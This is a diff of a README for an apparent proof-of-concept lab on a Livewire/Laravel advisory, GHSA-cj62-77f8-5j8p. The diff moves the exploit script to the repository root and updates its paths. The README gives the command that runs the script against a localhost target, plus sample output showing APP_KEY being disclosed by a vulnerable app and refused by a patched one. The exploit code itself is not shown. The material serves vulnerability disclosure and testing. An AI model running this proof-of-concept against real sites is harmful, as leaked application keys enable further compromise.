@@ -20,9 +20,9 @@ its public `source` is pointed at `phpinfo`, and the JSON encoder invokes it, so
 ## Layout
 
 ```
-docker/     Two default Laravel 12 apps, Livewire 4.4.13 (vulnerable) and 4.4.14 (patched),
-            each with one ordinary WithPagination component and nothing else added
-exploit/    HTTP proof-of-concept: discloses APP_KEY from a target URL
+GHSA-cj62-77f8-5j8p.py   HTTP proof-of-concept: discloses APP_KEY from a target URL
+docker/                  Two default Laravel 12 apps, Livewire 4.4.13 (vulnerable) and 4.4.14 (patched),
+                         each with one ordinary WithPagination component and nothing else added
 ```
 
 ## Quick start
@@ -37,7 +37,7 @@ docker compose up -d --build
 cd ..
 
 # 2. Disclose APP_KEY over HTTP (lab only)
-python3 exploit/GHSA-cj62-77f8-5j8p.py http://localhost:8888
+python3 GHSA-cj62-77f8-5j8p.py http://localhost:8888
 ```
 
 Expected: the key is read from the vulnerable app and refused by the patched one.
@@ -46,7 +46,7 @@ Expected: the key is read from the vulnerable app and refused by the patched one
 [+] http://localhost:8888 is VULNERABLE
 [+] APP_KEY disclosed over HTTP: base64:MTIzNDU2Nzg5MDEyMzQ1Njc4OTAxMjM0NTY3ODkwMTI=
 
-$ python3 exploit/GHSA-cj62-77f8-5j8p.py http://localhost:8889
+$ python3 GHSA-cj62-77f8-5j8p.py http://localhost:8889
 [-] http://localhost:8889: not vulnerable, or no WithPagination component found (try --path)
 ```
 
